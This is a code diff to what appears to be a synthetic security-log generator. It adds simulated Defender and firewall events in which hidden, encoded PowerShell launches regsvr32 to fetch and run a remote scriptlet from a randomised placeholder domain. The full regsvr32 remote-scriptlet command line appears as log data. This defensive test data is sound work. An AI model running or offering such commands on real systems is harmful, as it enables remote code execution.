@@ -770,7 +770,11 @@
                     "d7_pid": "{random.randint(1000, 65535)}",
                     "d7_time": "{(datetime.datetime.now(datetime.UTC) - datetime.timedelta(seconds=200)).strftime('%Y-%m-%dT%H:%M:%S.%f').rstrip('0').rstrip('.')}Z",
                     "d8_pid": "{random.randint(1000, 65535)}",
-                    "d8_time": "{(datetime.datetime.now(datetime.UTC) - datetime.timedelta(seconds=195)).strftime('%Y-%m-%dT%H:%M:%S.%f').rstrip('0').rstrip('.')}Z"
+                    "d8_time": "{(datetime.datetime.now(datetime.UTC) - datetime.timedelta(seconds=195)).strftime('%Y-%m-%dT%H:%M:%S.%f').rstrip('0').rstrip('.')}Z",
+                    "sct_host": "{''.join(random.choices(string.ascii_lowercase, k=12))}.{random.choice(['com', 'net'])}",
+                    "sct_ip": "{ipaddress.IPv4Address(random.randint(0x2d000000, 0x2dffffff))}",
+                    "rg_pid": "{random.randint(1000, 65535)}",
+                    "rg_time": "{(datetime.datetime.now(datetime.UTC) - datetime.timedelta(seconds=230)).strftime('%Y-%m-%dT%H:%M:%S.%f').rstrip('0').rstrip('.')}Z"
                 },
                 ".next": {
                     "mode": "sequential",
@@ -871,6 +875,86 @@
                                             "dest_ip": "{_session['dst_ip']}",
                                             "dest_port": "{_session['dst_port']}",
                                             "protocol": "tcp"
+                                        }
+                                    }
+                                ]
+                            }
+                        },
+                        {
+                            "#": "powershell.exe -> regsvr32.exe (remote scriptlet)",
+                            "operation": "log",
+                            "type": "msft-defender",
+                            "src_ip": "{src_ip}",
+                            "category": "DeviceProcessEvents",
+                            "properties": {
+                                "InitiatingProcessFolderPath": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+                                "InitiatingProcessFileName": "powershell.exe",
+                                "InitiatingProcessCommandLine": "powershell.exe -nop -w hidden -enc {ps_encoded}",
+                                "InitiatingProcessId": "{ps_pid}",
+                                "InitiatingProcessCreationTime": "{ps_time}",
+                                "InitiatingProcessIntegrityLevel": "Medium",
+                                "InitiatingProcessTokenElevation": "TokenElevationTypeLimited",
+                                "ActionType": "ProcessCreated",
+                                "FolderPath": "C:\\\\Windows\\\\System32\\\\regsvr32.exe",
+                                "FileName": "regsvr32.exe",
+                                "ProcessCommandLine": "regsvr32.exe /s /n /u /i:http://{sct_host}/office.sct scrobj.dll",
+                                "ProcessId": "{rg_pid}",
+                                "ProcessCreationTime": "{rg_time}",
+                                "ProcessIntegrityLevel": "Medium",
+                                "ProcessTokenElevation": "TokenElevationTypeLimited"
+                            }
+                        },
+                        {
+                            "#": "regsvr32 downloads the scriptlet (firewall / URL logs)",
+                            "operation": "internal.outbound",
+                            "type": "network",
+                            "src": "{src_ip}",
+                            "src_user": null,
+                            "src_host": null,
+                            "src_domain": null,
+                            "dst": "{sct_ip}",
+                            "dst_port": 80,
+                            "ip_protocol": "tcp",
+                            "app_protocol": "http",
+                            "fw_action": "allow",
+                            "http": {
+                                "default": {
+                                    "req_method": "GET",
+                                    "resp_status": 200,
+                                    "resp_bytes": "{random.randint(2048, 16384)}"
+                                },
+                                "dst": [
+                                    "http://{sct_host}/office.sct"
+                                ]
+                            },
+                            ".next": {
+                                "mode": "sequential",
+                                "sources": [
+                                    {
+                                        "#": "regsvr32.exe -> connection (matches the NGFW flow)",
+                                        "operation": "log",
+                                        "type": "msft-defender",
+                                        "src_ip": "{_session['src_ip']}",
+                                        "category": "DeviceNetworkEvents",
+                                        "properties": {
+                                            "InitiatingProcessFolderPath": "C:\\\\Windows\\\\System32\\\\regsvr32.exe",
+                                            "InitiatingProcessFileName": "regsvr32.exe",
+                                            "InitiatingProcessCommandLine": "regsvr32.exe /s /n /u /i:http://{sct_host}/office.sct scrobj.dll",
+                                            "InitiatingProcessId": "{rg_pid}",
+                                            "InitiatingProcessCreationTime": "{rg_time}",
+                                            "InitiatingProcessIntegrityLevel": "Medium",
+                                            "InitiatingProcessTokenElevation": "TokenElevationTypeLimited",
+                                            "InitiatingProcessParentFileName": "powershell.exe",
+                                            "InitiatingProcessParentId": "{ps_pid}",
+                                            "InitiatingProcessParentCreationTime": "{ps_time}",
+                                            "ActionType": "ConnectionSuccess",
+                                            "LocalIP": "{_session['src_ip']}",
+                                            "LocalPort": "{_session['src_port']}",
+                                            "RemoteIP": "{_session['remote_ip']}",
+                                            "RemotePort": "{_session['remote_port']}",
+                                            "RemoteIPType": "{'Private' if ipaddress.ip_address(str(_session['remote_ip'])).is_private else 'Public'}",
+                                            "RemoteUrl": "{_session.get('fqdn') or ''}",
+                                            "Protocol": "{'Udp' if _session.get('ip_protocol') == 'udp' else 'Tcp'}"
                                         }
                                     }
                                 ]
@@ -3052,7 +3136,11 @@
                     "d6_pid": "{random.randint(1000, 65535)}",
                     "d6_time": "{(datetime.datetime.now(datetime.UTC) - datetime.timedelta(seconds=195)).strftime('%Y-%m-%dT%H:%M:%S.%f').rstrip('0').rstrip('.')}Z",
                     "d7_pid": "{random.randint(1000, 65535)}",
-                    "d7_time": "{(datetime.datetime.now(datetime.UTC) - datetime.timedelta(seconds=190)).strftime('%Y-%m-%dT%H:%M:%S.%f').rstrip('0').rstrip('.')}Z"
+                    "d7_time": "{(datetime.datetime.now(datetime.UTC) - datetime.timedelta(seconds=190)).strftime('%Y-%m-%dT%H:%M:%S.%f').rstrip('0').rstrip('.')}Z",
+                    "sct_host": "{''.join(random.choices(string.ascii_lowercase, k=12))}.{random.choice(['com', 'net'])}",
+                    "sct_ip": "{ipaddress.IPv4Address(random.randint(0x2d000000, 0x2dffffff))}",
+                    "rg_pid": "{random.randint(1000, 65535)}",
+                    "rg_time": "{(datetime.datetime.now(datetime.UTC) - datetime.timedelta(seconds=230)).strftime('%Y-%m-%dT%H:%M:%S.%f').rstrip('0').rstrip('.')}Z"
                 },
                 ".next": {
                     "mode": "sequential",
@@ -3354,6 +3442,86 @@
                                             "dest_ip": "{_session['dst_ip']}",
                                             "dest_port": "{_session['dst_port']}",
                                             "protocol": "tcp"
+                                        }
+                                    }
+                                ]
+                            }
+                        },
+                        {
+                            "#": "powershell.exe -> regsvr32.exe (remote scriptlet)",
+                            "operation": "log",
+                            "type": "msft-defender",
+                            "src_ip": "{src_ip}",
+                            "category": "DeviceProcessEvents",
+                            "properties": {
+                                "InitiatingProcessFolderPath": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+                                "InitiatingProcessFileName": "powershell.exe",
+                                "InitiatingProcessCommandLine": "powershell.exe -nop -w hidden -enc {ps_encoded}",
+                                "InitiatingProcessId": "{ps_pid}",
+                                "InitiatingProcessCreationTime": "{ps_time}",
+                                "InitiatingProcessIntegrityLevel": "Medium",
+                                "InitiatingProcessTokenElevation": "TokenElevationTypeLimited",
+                                "ActionType": "ProcessCreated",
+                                "FolderPath": "C:\\\\Windows\\\\System32\\\\regsvr32.exe",
+                                "FileName": "regsvr32.exe",
+                                "ProcessCommandLine": "regsvr32.exe /s /n /u /i:http://{sct_host}/office.sct scrobj.dll",
+                                "ProcessId": "{rg_pid}",
+                                "ProcessCreationTime": "{rg_time}",
+                                "ProcessIntegrityLevel": "Medium",
+                                "ProcessTokenElevation": "TokenElevationTypeLimited"
+                            }
+                        },
+                        {
+                            "#": "regsvr32 downloads the scriptlet (firewall / URL logs)",
+                            "operation": "internal.outbound",
+                            "type": "network",
+                            "src": "{src_ip}",
+                            "src_user": null,
+                            "src_host": null,
+                            "src_domain": null,
+                            "dst": "{sct_ip}",
+                            "dst_port": 80,
+                            "ip_protocol": "tcp",
+                            "app_protocol": "http",
+                            "fw_action": "allow",
+                            "http": {
+                                "default": {
+                                    "req_method": "GET",
+                                    "resp_status": 200,
+                                    "resp_bytes": "{random.randint(2048, 16384)}"
+                                },
+                                "dst": [
+                                    "http://{sct_host}/office.sct"
+                                ]
+                            },
+                            ".next": {
+                                "mode": "sequential",
+                                "sources": [
+                                    {
+                                        "#": "regsvr32.exe -> connection (matches the NGFW flow)",
+                                        "operation": "log",
+                                        "type": "msft-defender",
+                                        "src_ip": "{_session['src_ip']}",
+                                        "category": "DeviceNetworkEvents",
+                                        "properties": {
+                                            "InitiatingProcessFolderPath": "C:\\\\Windows\\\\System32\\\\regsvr32.exe",
+                                            "InitiatingProcessFileName": "regsvr32.exe",
+                                            "InitiatingProcessCommandLine": "regsvr32.exe /s /n /u /i:http://{sct_host}/office.sct scrobj.dll",
+                                            "InitiatingProcessId": "{rg_pid}",
+                                            "InitiatingProcessCreationTime": "{rg_time}",
+                                            "InitiatingProcessIntegrityLevel": "Medium",
+                                            "InitiatingProcessTokenElevation": "TokenElevationTypeLimited",
+                                            "InitiatingProcessParentFileName": "powershell.exe",
+                                            "InitiatingProcessParentId": "{ps_pid}",
+                                            "InitiatingProcessParentCreationTime": "{ps_time}",
+                                            "ActionType": "ConnectionSuccess",
+                                            "LocalIP": "{_session['src_ip']}",
+                                            "LocalPort": "{_session['src_port']}",
+                                            "RemoteIP": "{_session['remote_ip']}",
+                                            "RemotePort": "{_session['remote_port']}",
+                                            "RemoteIPType": "{'Private' if ipaddress.ip_address(str(_session['remote_ip'])).is_private else 'Public'}",
+                                            "RemoteUrl": "{_session.get('fqdn') or ''}",
+                                            "Protocol": "{'Udp' if _session.get('ip_protocol') == 'udp' else 'Tcp'}"
                                         }
                                     }
                                 ]
